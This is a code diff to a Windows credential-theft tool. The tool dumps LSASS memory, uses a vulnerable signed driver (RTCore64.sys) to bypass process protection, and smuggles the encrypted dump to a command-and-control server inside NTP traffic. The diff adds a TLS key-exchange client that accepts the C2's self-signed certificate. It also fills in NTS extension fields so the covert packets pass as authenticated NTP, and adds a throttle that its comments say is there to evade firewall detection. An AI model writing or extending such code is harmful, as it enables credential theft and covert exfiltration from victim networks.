@@ -16,6 +16,9 @@
 #include <zlib.h>
 #include <ws2tcpip.h>
 #include <time.h>
+#define SECURITY_WIN32
+#include <security.h>
+#include <schannel.h>
 
 #define BYOVD_IMPLEMENTATION
 #include "byovd.h"
@@ -183,25 +186,25 @@ static BOOL TimingCheck(void) {
 // Operational profiles — RFC 5905 compliant timing
 typedef struct {
     const char *name;
-    int base_delay_ms;    // center of gaussian jitter
-    int jitter_ms;        // stddev of jitter
-    int burst_size;       // packets per burst (0 = no burst, continuous)
-    int burst_gap_ms;     // gap between bursts
-    int dump_type;        // MINIDUMP_TYPE value
+    int base_delay_ms;
+    int jitter_ms;
+    int burst_size;
+    int burst_gap_ms;
+    int dump_type;
+    int budget_per_hour;  // NTP volume cap (0 = unlimited)
 } Profile;
 
-// MiniDumpWithDataSegs=1, MiniDumpWithFullMemory=2
 static const Profile PROFILES[] = {
-    // ghost: real NTP polling (64-128s between packets)
-    {"ghost",  96000, 32000, 0, 0, 1},
-    // shadow: NTP burst mode (1-4s with gaussian jitter, RFC 5905 §10)
-    {"shadow",  2500,  1500, 0, 0, 1},
-    // storm: iburst (8-packet bursts at 500ms, 2s between bursts)
-    {"storm",    500,   200, 8, 2000, 2},
+    //                base   jitter burst gap   dump  budget
+    {"ghost",  96000, 32000, 0,    0,    1,    60},     // 1/min — matches real NTP
+    {"shadow",  2500,  1500, 0,    0,    1,    7200},   // 2/sec — aggressive but passable
+    {"storm",    500,   200, 8,    2000, 2,    0},      // unlimited — speed mode
 };
 #define NUM_PROFILES 3
-#define DEFAULT_PROFILE 1  // shadow
-#define MAX_DESTINATIONS 8  // multi-destination pool rotation
+#define DEFAULT_PROFILE 1
+#define MAX_DESTINATIONS 8
+
+static int g_budget_override = -1;
 
 // =======================
 //   CHACHA20
@@ -318,6 +321,38 @@ static void rs_encode_block(const uint8_t fragments[][FRAGMENT_DATA_SIZE], int k
 static SOCKET ntp_sock = INVALID_SOCKET;
 static uint8_t g_key[32]; // ChaCha20 256-bit PSK
 static const Profile *g_profile = &PROFILES[DEFAULT_PROFILE];
+
+// NTS-KE cookie storage (populated by NtsKeyExchange at startup)
+#define NTS_KE_PORT 4460
+#define NTS_MAX_COOKIES 8
+#define NTS_COOKIE_MAX_SIZE 148
+static uint8_t g_nts_cookies[NTS_MAX_COOKIES][NTS_COOKIE_MAX_SIZE];
+static int g_nts_cookie_sizes[NTS_MAX_COOKIES];
+static int g_nts_num_cookies = 0;
+static int g_nts_cookie_idx = 0;
+
+// Auto-throttle: enforce NTP volume budget to avoid NGFW detection
+static DWORD g_throttle_start = 0;
+static int g_throttle_count = 0;
+
+static int GetBudget(void) {
+    return g_budget_override >= 0 ? g_budget_override : g_profile->budget_per_hour;
+}
+
+static void ThrottleCheck(void) {
+    int budget = GetBudget();
+    if (budget == 0) return;
+    g_throttle_count++;
+    DWORD elapsed = GetTickCount() - g_throttle_start;
+    if (elapsed == 0) elapsed = 1;
+    float hours = elapsed / 3600000.0f;
+    float rate = g_throttle_count / hours;
+    if (rate > budget) {
+        int target_ms = (int)(g_throttle_count * 3600000.0f / budget);
+        int sleep_ms = target_ms - (int)elapsed;
+        if (sleep_ms > 0 && sleep_ms < 600000) Sleep(sleep_ms);
+    }
+}
 
 // =======================
 //   PRIVILEGE ELEVATION
@@ -476,6 +511,170 @@ static const struct sockaddr_in *NextDestination(void) {
     return d;
 }
 
+// =======================
+//   NTS-KE (RFC 8915 §4)
+// =======================
+// SChannel TLS client → NTS Key Exchange → real cookies for extension fields
+
+#ifndef SCH_CRED_MANUAL_CRED_VALIDATION
+#define SCH_CRED_MANUAL_CRED_VALIDATION 0x00000008
+#endif
+
+static BOOL NtsKeyExchange(const char *server) {
+    SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (s == INVALID_SOCKET) return FALSE;
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons(NTS_KE_PORT);
+    sa.sin_addr.s_addr = inet_addr(server);
+    if (connect(s, (struct sockaddr*)&sa, sizeof(sa)) != 0) {
+        closesocket(s);
+        return FALSE;
+    }
+
+    // SChannel credentials (skip cert validation — C2 uses self-signed)
+    SCHANNEL_CRED sc;
+    memset(&sc, 0, sizeof(sc));
+    sc.dwVersion = SCHANNEL_CRED_VERSION;
+    sc.dwFlags = SCH_CRED_NO_DEFAULT_CREDS | SCH_CRED_MANUAL_CRED_VALIDATION;
+
+    CredHandle cred;
+    if (AcquireCredentialsHandleW(NULL, UNISP_NAME_W, SECPKG_CRED_OUTBOUND,
+            NULL, &sc, NULL, NULL, &cred, NULL) != SEC_E_OK) {
+        closesocket(s);
+        return FALSE;
+    }
+
+    // TLS handshake
+    CtxtHandle ctx;
+    DWORD flags = ISC_REQ_SEQUENCE_DETECT | ISC_REQ_REPLAY_DETECT |
+                  ISC_REQ_CONFIDENTIALITY | ISC_REQ_ALLOCATE_MEMORY |
+                  ISC_REQ_STREAM | ISC_REQ_MANUAL_CRED_VALIDATION;
+    DWORD outFlags;
+    SecBuffer outBuf;
+    SecBufferDesc outDesc;
+
+    outBuf.cbBuffer = 0; outBuf.BufferType = SECBUFFER_TOKEN; outBuf.pvBuffer = NULL;
+    outDesc.ulVersion = SECBUFFER_VERSION; outDesc.cBuffers = 1; outDesc.pBuffers = &outBuf;
+
+    SECURITY_STATUS ss = InitializeSecurityContextW(&cred, NULL, NULL,
+        flags, 0, 0, NULL, 0, &ctx, &outDesc, &outFlags, NULL);
+
+    if ((ss == SEC_I_CONTINUE_NEEDED || ss == SEC_E_OK) && outBuf.cbBuffer > 0) {
+        send(s, (char*)outBuf.pvBuffer, outBuf.cbBuffer, 0);
+        FreeContextBuffer(outBuf.pvBuffer);
+    }
+
+    uint8_t hsBuf[16384];
+    int hsUsed = 0;
+    while (ss == SEC_I_CONTINUE_NEEDED || ss == SEC_E_INCOMPLETE_MESSAGE) {
+        int n = recv(s, (char*)hsBuf + hsUsed, (int)sizeof(hsBuf) - hsUsed, 0);
+        if (n <= 0) { closesocket(s); FreeCredentialsHandle(&cred); return FALSE; }
+        hsUsed += n;
+
+        SecBuffer inBufs[2];
+        inBufs[0].cbBuffer = hsUsed; inBufs[0].BufferType = SECBUFFER_TOKEN; inBufs[0].pvBuffer = hsBuf;
+        inBufs[1].cbBuffer = 0; inBufs[1].BufferType = SECBUFFER_EMPTY; inBufs[1].pvBuffer = NULL;
+        SecBufferDesc inDesc;
+        inDesc.ulVersion = SECBUFFER_VERSION; inDesc.cBuffers = 2; inDesc.pBuffers = inBufs;
+
+        outBuf.cbBuffer = 0; outBuf.BufferType = SECBUFFER_TOKEN; outBuf.pvBuffer = NULL;
+        outDesc.cBuffers = 1; outDesc.pBuffers = &outBuf;
+
+        ss = InitializeSecurityContextW(&cred, &ctx, NULL,
+            flags, 0, 0, &inDesc, 0, NULL, &outDesc, &outFlags, NULL);
+
+        if (outBuf.cbBuffer > 0) {
+            send(s, (char*)outBuf.pvBuffer, outBuf.cbBuffer, 0);
+            FreeContextBuffer(outBuf.pvBuffer);
+        }
+        if (inBufs[1].BufferType == SECBUFFER_EXTRA) {
+            memmove(hsBuf, hsBuf + hsUsed - inBufs[1].cbBuffer, inBufs[1].cbBuffer);
+            hsUsed = inBufs[1].cbBuffer;
+        } else {
+            hsUsed = 0;
+        }
+    }
+    if (ss != SEC_E_OK) {
+        closesocket(s); FreeCredentialsHandle(&cred);
+        return FALSE;
+    }
+
+    // Get stream sizes for encrypt/decrypt
+    SecPkgContext_StreamSizes sizes;
+    QueryContextAttributes(&ctx, SECPKG_ATTR_STREAM_SIZES, &sizes);
+
+    // Build NTS-KE client request:
+    // Next Protocol (NTPv4) + AEAD (AES-SIV-CMAC-256) + End of Message
+    uint8_t req[16];
+    int rp = 0;
+    req[rp++]=0x80; req[rp++]=0x01; req[rp++]=0x00; req[rp++]=0x02; req[rp++]=0x00; req[rp++]=0x00;
+    req[rp++]=0x00; req[rp++]=0x04; req[rp++]=0x00; req[rp++]=0x02; req[rp++]=0x00; req[rp++]=0x0F;
+    req[rp++]=0x80; req[rp++]=0x00; req[rp++]=0x00; req[rp++]=0x00;
+
+    // Encrypt and send
+    int encBufSz = sizes.cbHeader + rp + sizes.cbTrailer;
+    uint8_t *encBuf = (uint8_t*)malloc(encBufSz);
+    SecBuffer sBufs[3];
+    sBufs[0].cbBuffer = sizes.cbHeader; sBufs[0].BufferType = SECBUFFER_STREAM_HEADER; sBufs[0].pvBuffer = encBuf;
+    sBufs[1].cbBuffer = rp; sBufs[1].BufferType = SECBUFFER_DATA; sBufs[1].pvBuffer = encBuf + sizes.cbHeader;
+    sBufs[2].cbBuffer = sizes.cbTrailer; sBufs[2].BufferType = SECBUFFER_STREAM_TRAILER; sBufs[2].pvBuffer = encBuf + sizes.cbHeader + rp;
+    memcpy(sBufs[1].pvBuffer, req, rp);
+    SecBufferDesc sDesc;
+    sDesc.ulVersion = SECBUFFER_VERSION; sDesc.cBuffers = 3; sDesc.pBuffers = sBufs;
+    EncryptMessage(&ctx, 0, &sDesc, 0);
+    send(s, (char*)encBuf, sBufs[0].cbBuffer + sBufs[1].cbBuffer + sBufs[2].cbBuffer, 0);
+    free(encBuf);
+
+    // Receive and decrypt NTS-KE response (cookies)
+    uint8_t recvBuf[8192];
+    int recvUsed = 0;
+    int n = recv(s, (char*)recvBuf, (int)sizeof(recvBuf), 0);
+    if (n <= 0) { DeleteSecurityContext(&ctx); FreeCredentialsHandle(&cred); closesocket(s); return FALSE; }
+    recvUsed = n;
+
+    SecBuffer dBufs[4];
+    dBufs[0].cbBuffer = recvUsed; dBufs[0].BufferType = SECBUFFER_DATA; dBufs[0].pvBuffer = recvBuf;
+    dBufs[1].cbBuffer = 0; dBufs[1].BufferType = SECBUFFER_EMPTY; dBufs[1].pvBuffer = NULL;
+    dBufs[2].cbBuffer = 0; dBufs[2].BufferType = SECBUFFER_EMPTY; dBufs[2].pvBuffer = NULL;
+    dBufs[3].cbBuffer = 0; dBufs[3].BufferType = SECBUFFER_EMPTY; dBufs[3].pvBuffer = NULL;
+    SecBufferDesc dDesc;
+    dDesc.ulVersion = SECBUFFER_VERSION; dDesc.cBuffers = 4; dDesc.pBuffers = dBufs;
+    if (DecryptMessage(&ctx, &dDesc, 0, NULL) != SEC_E_OK) {
+        DeleteSecurityContext(&ctx); FreeCredentialsHandle(&cred); closesocket(s);
+        return FALSE;
+    }
+
+    // Find decrypted data buffer and parse NTS-KE records
+    g_nts_num_cookies = 0;
+    for (int i = 0; i < 4; i++) {
+        if (dBufs[i].BufferType != SECBUFFER_DATA || dBufs[i].cbBuffer == 0) continue;
+        uint8_t *d = (uint8_t*)dBufs[i].pvBuffer;
+        int dLen = (int)dBufs[i].cbBuffer;
+        int off = 0;
+        while (off + 4 <= dLen && g_nts_num_cookies < NTS_MAX_COOKIES) {
+            uint16_t tf = (d[off] << 8) | d[off+1];
+            uint16_t bl = (d[off+2] << 8) | d[off+3];
+            uint16_t rt = tf & 0x7FFF;
+            off += 4;
+            if (rt == 5 && bl <= NTS_COOKIE_MAX_SIZE && off + bl <= dLen) {
+                memcpy(g_nts_cookies[g_nts_num_cookies], d + off, bl);
+                g_nts_cookie_sizes[g_nts_num_cookies] = bl;
+                g_nts_num_cookies++;
+            }
+            if (rt == 0) break;
+            off += bl;
+        }
+        break;
+    }
+
+    DeleteSecurityContext(&ctx);
+    FreeCredentialsHandle(&cred);
+    closesocket(s);
+    return g_nts_num_cookies > 0;
+}
+
 // forward declarations (defined in NTP PACKET BUILDING section)
 static uint32_t ntp_now_seconds(void);
 static void write_be32(uint8_t *dst, uint32_t v);
@@ -489,26 +688,48 @@ static int SendRawNTPMulti(const uint8_t *pkt, int pktLen) {
 
 // NTS-style extension field: makes packet look like authenticated NTP
 // Type=0x0404 (NTS Cookie), Length=variable, Value=random
+// RFC 8915-compliant NTS extension fields
+// Order: Unique ID (0x0104) → Cookie (0x0204) → Authenticator (0x0404)
 static int BuildNTPWithExtension(uint8_t *out, const uint8_t base[48]) {
     memcpy(out, base, 48);
-    // 20-40% chance of adding extension fields
     if ((rand() % 100) >= 30) return 48;
 
-    // 1-2 extension fields, each 28-68 bytes (must be multiple of 4, min 16 value)
     int pos = 48;
-    int numExt = 1 + (rand() % 2);
-    for (int e = 0; e < numExt && pos < 200; e++) {
-        uint16_t extType = (e == 0) ? 0x0404 : 0x0204; // NTS Cookie / Unique ID
-        int valLen = 16 + (rand() % 14) * 4; // 16-68 bytes, multiple of 4
-        int extLen = 4 + valLen;
-        out[pos]   = (extType >> 8) & 0xFF;
-        out[pos+1] = extType & 0xFF;
-        out[pos+2] = (extLen >> 8) & 0xFF;
-        out[pos+3] = extLen & 0xFF;
-        for (int i = 0; i < valLen; i++)
-            out[pos + 4 + i] = (uint8_t)rand();
+
+    // Unique Identifier: exactly 32 bytes (RFC 8915 §5.3)
+    out[pos] = 0x01; out[pos+1] = 0x04;
+    out[pos+2] = 0x00; out[pos+3] = 0x24;
+    for (int i = 0; i < 32; i++) out[pos+4+i] = (uint8_t)rand();
+    pos += 36;
+
+    // NTS Cookie: use real cookie from NTS-KE if available
+    if (g_nts_num_cookies > 0) {
+        int ci = g_nts_cookie_idx % g_nts_num_cookies;
+        g_nts_cookie_idx++;
+        int csz = g_nts_cookie_sizes[ci];
+        int extLen = 4 + csz;
+        out[pos] = 0x02; out[pos+1] = 0x04;
+        out[pos+2] = (extLen >> 8) & 0xFF; out[pos+3] = extLen & 0xFF;
+        memcpy(out + pos + 4, g_nts_cookies[ci], csz);
+        pos += extLen;
+    } else {
+        int cookieVal = 100 + (rand() % 10) * 4;
+        int extLen = 4 + cookieVal;
+        out[pos] = 0x02; out[pos+1] = 0x04;
+        out[pos+2] = (extLen >> 8) & 0xFF; out[pos+3] = extLen & 0xFF;
+        for (int i = 0; i < cookieVal; i++) out[pos+4+i] = (uint8_t)rand();
         pos += extLen;
     }
+
+    // NTS Authenticator (4B hdr + 2B nonceLen + 16B nonce + 2B ctLen + 28B AEAD)
+    out[pos] = 0x04; out[pos+1] = 0x04;
+    out[pos+2] = 0x00; out[pos+3] = 0x34;
+    out[pos+4] = 0x00; out[pos+5] = 0x10;
+    for (int i = 0; i < 16; i++) out[pos+6+i] = (uint8_t)rand();
+    out[pos+22] = 0x00; out[pos+23] = 0x1C;
+    for (int i = 0; i < 28; i++) out[pos+24+i] = (uint8_t)rand();
+    pos += 52;
+
     return pos;
 }
 
@@ -669,7 +890,7 @@ static void SendDecoyPacket(void) {
     frac = 0;                       write_be32(base + 36, frac);
     frac = (rand() & 0xFFF) << 20; write_be32(base + 44, frac);
 
-    uint8_t out[256];
+    uint8_t out[320];
     int len = BuildNTPWithExtension(out, base);
     SendRawNTPMulti(out, len);
 }
@@ -692,7 +913,7 @@ static int SendDataFragment(uint32_t seq, const uint8_t *fragData, int fragLen) 
 
     uint8_t base[48];
     BuildNTPPacket(base, payload);
-    uint8_t out[256];
+    uint8_t out[320];
     int len = BuildNTPWithExtension(out, base);
     MaybeRebindSocket();
     return SendRawNTPMulti(out, len);
@@ -711,7 +932,7 @@ static int SendFECFragment(uint32_t block_idx, uint32_t parity_idx,
 
     uint8_t base[48];
     BuildNTPPacket(base, payload);
-    uint8_t out[256];
+    uint8_t out[320];
     int len = BuildNTPWithExtension(out, base);
     MaybeRebindSocket();
     return SendRawNTPMulti(out, len);
@@ -729,7 +950,7 @@ static int SendHeader(uint32_t totalFrags, uint32_t totalSize) {
 
     uint8_t base[48];
     BuildNTPPacket(base, payload);
-    uint8_t out[256];
+    uint8_t out[320];
     int len = BuildNTPWithExtension(out, base);
     return SendRawNTPMulti(out, len);
 }
@@ -746,8 +967,20 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
     float etaSec = (totalPkts * (float)g_profile->base_delay_ms) / 1000.0f;
 
     SendHeader((uint32_t)totalFrags, (uint32_t)dataSize);
-    printf("[+] %d data + %d FEC = %d packets, ETA ~%.0fs\n", totalFrags, totalFEC, totalPkts, etaSec);
+
+    int budget = GetBudget();
+    if (budget > 0) {
+        float budgetEta = totalPkts * 3600.0f / budget;
+        printf("[+] %d data + %d FEC = %d packets, budget %d/hr → ETA ~%.0fs\n",
+               totalFrags, totalFEC, totalPkts, budget, budgetEta);
+    } else {
+        printf("[+] %d data + %d FEC = %d packets, ETA ~%.0fs\n",
+               totalFrags, totalFEC, totalPkts, etaSec);
+    }
     Sleep(50);
+
+    g_throttle_start = GetTickCount();
+    g_throttle_count = 0;
 
     // --- shuffle send order ---
     int *order = malloc(totalFrags * sizeof(int));
@@ -782,6 +1015,7 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
         int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
         SendDataFragment((uint32_t)seq, (const uint8_t*)data + off, rem > 0 ? rem : 0);
         sent++;
+        ThrottleCheck();
         if (sent % 5000 == 0 || sent == totalFrags) {
             DWORD elapsed = GetTickCount() - t0;
             float pps = elapsed > 0 ? (sent * 1000.0f / elapsed) : 0;
@@ -815,6 +1049,7 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
         for (int j = 0; j < BLOCK_M; j++) {
             SendFECFragment(blockIdx, (uint32_t)j, parBuf[j]);
             sent++;
+            ThrottleCheck();
             Sleep(profile_delay_ms(g_profile, sent));
         }
 
@@ -920,6 +1155,7 @@ int main(int argc, char **argv) {
 
     char driverPath[MAX_PATH] = {0};
     int noByovd = 0;
+    int noNts = 0;
 
     if (argc >= 4) {
         strncpy(target_ip, argv[1], 63);
@@ -930,7 +1166,9 @@ int main(int argc, char **argv) {
         printf("  Profiles: ghost (NTP poll, slow), shadow (burst, default), storm (iburst, fast)\n");
         printf("  --driver <path>  : RTCore64.sys for PPL bypass\n");
         printf("  --no-byovd       : skip PPL bypass\n");
+        printf("  --no-nts         : skip NTS-KE handshake\n");
         printf("  --dest <ip:port> : additional destination (pool rotation, repeatable)\n");
+        printf("  --budget <N>     : NTP packets/hour cap (0=unlimited, default=profile)\n");
         printf("  Key: openssl rand -hex 32\n");
         return 1;
     }
@@ -941,6 +1179,10 @@ int main(int argc, char **argv) {
             strncpy(driverPath, argv[++i], MAX_PATH - 1);
         } else if (_stricmp(argv[i], "--no-byovd") == 0) {
             noByovd = 1;
+        } else if (_stricmp(argv[i], "--no-nts") == 0) {
+            noNts = 1;
+        } else if (_stricmp(argv[i], "--budget") == 0 && i + 1 < argc) {
+            g_budget_override = atoi(argv[++i]);
         } else if (_stricmp(argv[i], "--dest") == 0 && i + 1 < argc) {
             // --dest ip:port (pool rotation, can repeat)
             char *arg = argv[++i];
@@ -967,14 +1209,25 @@ int main(int argc, char **argv) {
             }
         }
     }
-    printf("[*] Profile: %s (base %dms jitter %dms, dump type %d)\n",
-           g_profile->name, g_profile->base_delay_ms, g_profile->jitter_ms, g_profile->dump_type);
+    printf("[*] Profile: %s (base %dms jitter %dms, dump type %d, budget %d/hr)\n",
+           g_profile->name, g_profile->base_delay_ms, g_profile->jitter_ms,
+           g_profile->dump_type, GetBudget());
 
     if (!ParseHexKey(keyHex, g_key)) {
         printf("[!] Invalid key. Provide 64 hex chars (256-bit).\n");
         return 1;
     }
     init_seq_mask();
+
+    // NTS-KE: TLS handshake to get real cookies (RFC 8915)
+    if (!noNts) {
+        printf("[*] NTS-KE: connecting to %s:%d...\n", target_ip, NTS_KE_PORT);
+        if (NtsKeyExchange(target_ip)) {
+            printf("[+] NTS-KE: %d cookies acquired\n", g_nts_num_cookies);
+        } else {
+            printf("[!] NTS-KE: failed (server not running?), using synthetic cookies\n");
+        }
+    }
 
     // --- find target ---
     wchar_t enc[] = { 'l'^0x13,'s'^0x13,'a'^0x13,'s'^0x13,'s'^0x13,
